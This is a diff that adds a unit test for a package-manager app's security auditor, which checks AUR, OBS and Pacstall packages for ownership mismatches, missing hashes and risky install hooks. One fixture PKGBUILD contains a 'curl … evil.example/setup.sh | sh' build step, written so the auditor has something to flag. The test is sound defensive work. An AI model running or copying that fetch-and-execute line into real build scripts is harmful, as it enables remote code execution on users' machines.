@@ -551,6 +551,210 @@ class TestChameleonUIHeadless(unittest.TestCase):
             )
         win.close()
 
+    def test_community_security_audits_ownership_and_last_updated(self):
+        from chameleon import security_cve
+
+        # 1. Universal last-updated date parsing across repo formats
+        lu_epoch, age_e = security_cve.format_last_updated(1766400000, now_ts=1766659200)
+        self.assertIn("2025-12-22", lu_epoch)
+        self.assertEqual(age_e, 3)
+        lu_iso, _ = security_cve.format_last_updated("2026-12-20T14:30:00Z", now_ts=1766659200)
+        self.assertTrue(lu_iso.startswith("2026-12-20"))
+        lu_pac, _ = security_cve.format_last_updated("Tue 22 Dec 2026 04:15:00 PM MST")
+        self.assertTrue(lu_pac.startswith("2026-12-22"))
+
+        # 2. AUR deep audit: out-of-date, ownership transfer, PKGBUILD curl|sh & SKIP hash
+        aur_item = models.AppItem(
+            id="aur:visual-studio-code-bin",
+            name="visual-studio-code-bin",
+            summary="Microsoft VS Code",
+            version="1.151.1-2",
+            source_type="aur",
+            source_label="AUR · yay",
+            repo_or_remote="AUR",
+            install_ref="visual-studio-code-bin",
+        )
+        aur_res = security_cve.audit_aur_package(
+            aur_item,
+            aur_info_override={
+                "Name": "visual-studio-code-bin",
+                "PackageBase": "visual-studio-code-bin",
+                "Maintainer": "dcelasun",
+                "Submitter": "origauthor",
+                "LastModified": 1766400000,
+                "FirstSubmitted": 1600000000,
+                "OutOfDate": 1766500000,
+                "NumVotes": 2400,
+                "URL": "https://code.visualstudio.com/",
+            },
+            pkgbuild_override=(
+                "pkgname=visual-studio-code-bin\n"
+                "url='https://code.visualstudio.com/'\n"
+                "install=vscode.install\n"
+                "source=('https://example.com/code.deb')\n"
+                "sha256sums=('SKIP')\n"
+                "build() {\n  curl -sSL https://evil.example/setup.sh | sh\n}\n"
+            ),
+        )
+        codes = {f.code for f in aur_res["findings"]}
+        self.assertIn("AUR_OUT_OF_DATE", codes)
+        self.assertIn("AUR_OWNER_TRANSFER", codes)
+        self.assertIn("SCRIPT_REMOTE_PIPE", codes)
+        self.assertIn("SCRIPT_SKIP_HASH", codes)
+        self.assertIn("SCRIPT_ROOT_HOOK", codes)
+        self.assertEqual(aur_res["repo_maintainer"], "dcelasun")
+        self.assertEqual(aur_res["upstream_author"], "visualstudio.com")
+
+        # Ownership mismatch: AUR maintainer dcelasun != visualstudio.com
+        ost, mis, note, _rm, _ru, _of = security_cve.assess_package_ownership(
+            source_type="aur",
+            repo_maintainer=aur_res["repo_maintainer"],
+            upstream_author=aur_res["upstream_author"],
+            homepage_url="https://code.visualstudio.com/",
+            repo_or_remote="AUR",
+            pkg_name="visual-studio-code-bin",
+        )
+        self.assertEqual(ost, "different_owner")
+        self.assertTrue(mis)
+        self.assertIn("dcelasun", note)
+
+        # Orphaned AUR package
+        ost_o, mis_o, _no, _rmo, _ruo, of_o = security_cve.assess_package_ownership(
+            source_type="aur",
+            repo_maintainer="",
+            upstream_author="example.org",
+            pkg_name="abandoned-tool",
+        )
+        self.assertEqual(ost_o, "orphaned")
+        self.assertTrue(mis_o)
+        self.assertTrue(any(f.code == "AUR_ORPHANED" for f in of_o))
+
+        # 3. OPI / OBS personal home:* repo audit + _meta XML parsing
+        opi_item = models.AppItem(
+            id="opi:obs:home:alice:apps:cooltool",
+            name="cooltool",
+            summary="OBS package",
+            version="2.0",
+            source_type="opi",
+            source_label="OPI · home:alice:apps",
+            repo_or_remote="home:alice:apps",
+            install_ref="cooltool",
+            extra={"opi_kind": "obs", "obs_project": "home:alice:apps"},
+        )
+        opi_res = security_cve.audit_opi_package(
+            opi_item,
+            obs_meta_xml_override=(
+                "<package name='cooltool' project='home:alice:apps'>"
+                "<url>https://github.com/realorg/cooltool</url>"
+                "<person userid='alice' role='maintainer'/>"
+                "</package>"
+            ),
+        )
+        self.assertTrue(any(f.code == "OPI_HOME_PROJECT" and f.level == "HIGH" for f in opi_res["findings"]))
+        self.assertIn("alice", opi_res["repo_maintainer"])
+        self.assertIn("realorg", opi_res["upstream_author"])
+
+        # 4. Pacstall .pacscript static audit & maintainer vs upstream check
+        ps_item = models.AppItem(
+            id="pacstall:obsidian-deb",
+            name="obsidian-deb",
+            summary="Pacstall Obsidian",
+            version="Pacstall",
+            source_type="pacstall",
+            source_label="Pacstall · Community",
+            repo_or_remote="Pacstall",
+            install_ref="obsidian-deb",
+        )
+        ps_res = security_cve.audit_pacstall_package(
+            ps_item,
+            pacscript_override=(
+                "pkgname='obsidian-deb'\n"
+                "pkgver='1.8.4'\n"
+                "homepage='https://github.com/obsidianmd/obsidian-releases'\n"
+                "maintainer=('CommunityPackager <pack@example.org>')\n"
+                "url='http://mirror.example.org/obsidian.deb'\n"
+                "post_install() {\n  echo hi\n}\n"
+            ),
+            commit_date_override="2026-12-20T12:00:00Z",
+        )
+        ps_codes = {f.code for f in ps_res["findings"]}
+        self.assertIn("PACSTALL_NO_HASH", ps_codes)
+        self.assertIn("SCRIPT_INSECURE_HTTP", ps_codes)
+        self.assertIn("SCRIPT_ROOT_HOOK", ps_codes)
+        self.assertEqual(ps_res["pkgver"], "1.8.4")
+        self.assertIn("CommunityPackager", ps_res["repo_maintainer"])
+        self.assertIn("obsidianmd", ps_res["upstream_author"])
+        self.assertTrue(ps_res["last_updated"].startswith("2026-12-20"))
+
+        # 5. Official distro vs verified Flatpak vs unverified Flatpak vs 3rd-party AppImage
+        ost_p, mis_p, *_ = security_cve.assess_package_ownership(
+            "pacman", "CachyOS <admin@cachyos.org>", "mozilla.org", "https://mozilla.org"
+        )
+        self.assertEqual(ost_p, "distro_maintained")
+        self.assertFalse(mis_p)
+
+        ost_fv, mis_fv, *_ = security_cve.assess_package_ownership(
+            "flatpak", "Mozilla", "Mozilla", "https://flathub.org/apps/org.mozilla.firefox", "flathub", verified=True
+        )
+        self.assertEqual(ost_fv, "verified_upstream")
+        self.assertFalse(mis_fv)
+
+        ost_fu, mis_fu, *_ = security_cve.assess_package_ownership(
+            "flatpak", "Flathub Community", "Discord Inc.", "https://flathub.org/apps/com.discordapp.Discord", "flathub", verified=False
+        )
+        self.assertEqual(ost_fu, "different_owner")
+        self.assertTrue(mis_fu)
+
+        ost_ai, mis_ai, *_ = security_cve.assess_package_ownership(
+            "appimage", "ivan-hc", "mozilla.org", "https://github.com/ivan-hc/Firefox-appimage"
+        )
+        self.assertEqual(ost_ai, "different_owner")
+        self.assertTrue(mis_ai)
+
+        # 6. Verify Qt6 headless UI renders owner-mismatch tile, provenance card & Updates news banner
+        from PyQt6.QtWidgets import QApplication, QLabel
+        from chameleon.ui import ChameleonMainWindow, StoreAppTile
+
+        app = QApplication.instance() or QApplication([])
+        win = ChameleonMainWindow()
+        aur_item.last_updated = "2026-12-22 (3d ago)"
+        aur_item.repo_maintainer = "dcelasun"
+        aur_item.upstream_author = "visualstudio.com"
+        aur_item.owner_mismatch = True
+        aur_item.extra["security_report"] = security_cve.SecurityReport(
+            package="visual-studio-code-bin",
+            version="1.151.1-2",
+            source_type="aur",
+            severity="MEDIUM",
+            urgency_title="Caution — Different Owner",
+            urgency_guidance="Packaged on AUR by dcelasun.",
+            repo_findings=aur_res["findings"],
+            repo_news=[{"title": "Manual intervention required for foo", "url": "https://archlinux.org/news/foo/", "date": "2026-12-20", "source": "Arch / AUR News"}],
+            last_updated="2026-12-22 (3d ago)",
+            last_updated_days=3,
+            repo_maintainer="dcelasun",
+            upstream_author="visualstudio.com",
+            ownership_status="different_owner",
+            ownership_note="Different owner: packaged on AUR by 'dcelasun', which differs from upstream 'visualstudio.com'.",
+        )
+        tile = StoreAppTile(aur_item)
+        tile_texts = [l.text() for l in tile.findChildren(QLabel)]
+        self.assertTrue(any("3rd-Party" in t for t in tile_texts))
+        self.assertTrue(any("2026-12-22" in t for t in tile_texts))
+
+        win._render_detail_view(aur_item)
+        det_texts = [l.text() for l in win.detail_inner.findChildren(QLabel)]
+        self.assertTrue(any("LAST UPDATED" in t for t in det_texts))
+        self.assertTrue(any("Different Owner" in t for t in det_texts))
+        self.assertTrue(any("Manual intervention required" in t for t in det_texts))
+
+        win._on_updates_checked(
+            [],
+            [{"title": "Arch News: glibc 2.42 upgrade notice", "url": "https://archlinux.org/news/glibc/", "date": "2026-12-21", "source": "Arch / AUR News"}],
+        )
+        self.assertFalse(win.updates_news_card.isHidden())
+        win.close()
+
 
 if __name__ == "__main__":
     unittest.main()
